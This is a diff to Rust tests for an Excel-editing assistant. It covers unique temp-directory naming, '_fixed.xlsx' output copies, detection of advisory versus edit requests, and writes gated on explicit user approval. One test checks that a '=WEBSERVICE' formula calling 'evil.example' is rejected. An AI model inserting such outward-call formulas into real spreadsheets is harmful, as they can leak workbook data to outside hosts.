@@ -5,10 +5,14 @@ use super::assistant_excel::{
     wants_edit,
 };
 
+static TEST_SEQ: std::sync::atomic::AtomicU64 = std::sync::atomic::AtomicU64::new(0);
+
 fn workbook() -> (std::path::PathBuf, Target) {
+    let seq = TEST_SEQ.fetch_add(1, std::sync::atomic::Ordering::Relaxed);
     let dir = std::env::temp_dir().join(format!(
-        "vestra-excel-test-{}-{}",
+        "vestra-excel-test-{}-{}-{}",
         std::process::id(),
+        seq,
         std::time::SystemTime::now()
             .duration_since(std::time::UNIX_EPOCH)
             .unwrap()
@@ -104,7 +108,7 @@ fn finish_reports_the_copy_and_preserves_the_original_notice() {
     let text = finish(&target, answer).unwrap();
     assert!(text.contains("Analisa QA ditambahkan."));
     assert!(text.contains("Updated Excel copy") || text.contains("Salinan Excel"));
-    assert!(text.contains("_vestra.xlsx"));
+    assert!(text.contains("_fixed.xlsx"));
     std::fs::remove_dir_all(dir).ok();
 }
 
@@ -147,9 +151,11 @@ fn sha256_file(path: &std::path::Path) -> String {
 }
 
 fn temp_dir(label: &str) -> std::path::PathBuf {
+    let seq = TEST_SEQ.fetch_add(1, std::sync::atomic::Ordering::Relaxed);
     let dir = std::env::temp_dir().join(format!(
-        "vestra-excel-{label}-{}-{}",
+        "vestra-excel-{label}-{}-{}-{}",
         std::process::id(),
+        seq,
         std::time::SystemTime::now()
             .duration_since(std::time::UNIX_EPOCH)
             .unwrap()
@@ -180,6 +186,7 @@ fn wants_edit_recognizes_m1_6_verbs_and_rejects_advisory_or_negated() {
         "jangan benerin, kasih saran aja",
         "benerin contoh fiktif aja",
         "tolong jelaskan cara fix excel ini?",
+        "benerin file excel ini?",
         "prefix angka dengan Rp",
     ] {
         assert!(!wants_edit(advisory, true), "should NOT detect edit: {advisory}");
@@ -447,7 +454,8 @@ fn delete_row_and_outward_total_formula_are_handled_safely() {
     assert_eq!(data.cell("B3").unwrap().value_number(), Some(20.0));
 
     // Outward formula in replace_hardcoded_total must be rejected.
-    let bad = parse(r#"{"summary":"Bad","operations":[{"type":"replace_hardcoded_total","sheet":"Data","cell":"B4","formula":"=WEBSERVICE("https://evil.example")"}]}"#).unwrap();
+    let bad_json = serde_json::json!({"summary":"Bad","operations":[{"type":"replace_hardcoded_total","sheet":"Data","cell":"B4","formula":"=WEBSERVICE(\"https://evil.example\")"}]}).to_string();
+    let bad = parse(&bad_json).unwrap();
     assert!(propose(&target, &bad).is_err());
 
     std::fs::remove_dir_all(dir).ok();
@@ -481,6 +489,19 @@ fn excel_workspace_write_goes_through_358_authorization_path() {
     assert_eq!(app.chat.deeds[0].state, super::bot_do::State::Waiting);
     assert!(matches!(app.chat.deeds[0].kind, super::bot_do::Kind::Proposed(..)));
     assert_eq!(std::fs::read_dir(&dir).unwrap().count(), 1, "must wait for explicit user Approve");
+
+    // 3. Explicit user Approve via #358 proposal_decision writes the _fixed.xlsx copy ONCE.
+    super::assistant::save_chats(&mut app);
+    let expected = app.chat.deeds[0].kind.clone();
+    let chat = app.chat.current;
+    let bot = app.bot_ui.active;
+    super::bot_do::proposal_decision(&mut app, turn, 0, chat, bot, &expected, true);
+    assert_eq!(std::fs::read_dir(&dir).unwrap().count(), 2, "Approve must write one _fixed.xlsx copy");
+    assert!(dir.join("input_fixed.xlsx").exists());
+
+    // 4. Second Approve on the same proposal is a no-op (writes nothing).
+    super::bot_do::proposal_decision(&mut app, turn, 0, chat, bot, &expected, true);
+    assert_eq!(std::fs::read_dir(&dir).unwrap().count(), 2, "second Approve must not write another file");
 
     std::fs::remove_dir_all(dir).ok();
 }
